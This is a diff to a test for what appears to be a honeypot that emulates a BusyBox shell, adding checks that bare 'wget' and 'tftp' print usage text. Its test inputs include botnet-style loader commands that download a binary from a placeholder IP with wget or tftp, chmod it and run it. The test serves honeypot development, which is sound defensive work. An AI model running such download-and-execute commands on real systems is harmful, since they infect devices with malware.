@@ -24,6 +24,10 @@ def test_session_answers_like_busybox():
     assert s.run_line("/bin/busybox echo -e '\\147\\141\\171'") == b"gay\r\n"
     assert s.run_line("cat /bin/echo") == ELF_HEADER
     assert b"ARMv7" in s.run_line("cat /proc/cpuinfo")
+    # Called bare (a loader checking the applet exists), wget and tftp print their usage, not
+    # an empty line that makes some bots give up.
+    assert b"Usage: wget" in s.run_line("wget")
+    assert b"Usage: tftp" in s.run_line("tftp")
     assert s.run_line("cd /tmp || cd /var/run; /bin/busybox wget http://198.51.100.9/bins/x.arm7"
                       " -O dvr; chmod 777 dvr; ./dvr telnet.arm; /bin/busybox IHCCE") \
         .endswith(b"IHCCE: applet not found\r\n")
@@ -31,7 +35,7 @@ def test_session_answers_like_busybox():
     s.run_line("tftp -g -r mips 203.0.113.4; echo -ne '\\x7f\\x45\\x4c\\x46' > .s")
     assert "203.0.113.4" in s.downloads and s.echo_bytes == 4
     assert s.run_line("foo") == b"-sh: foo: not found\r\n"
-    assert len(s.commands) == 9
+    assert len(s.commands) == 11
 
 
 def run_shell(cfg, script):
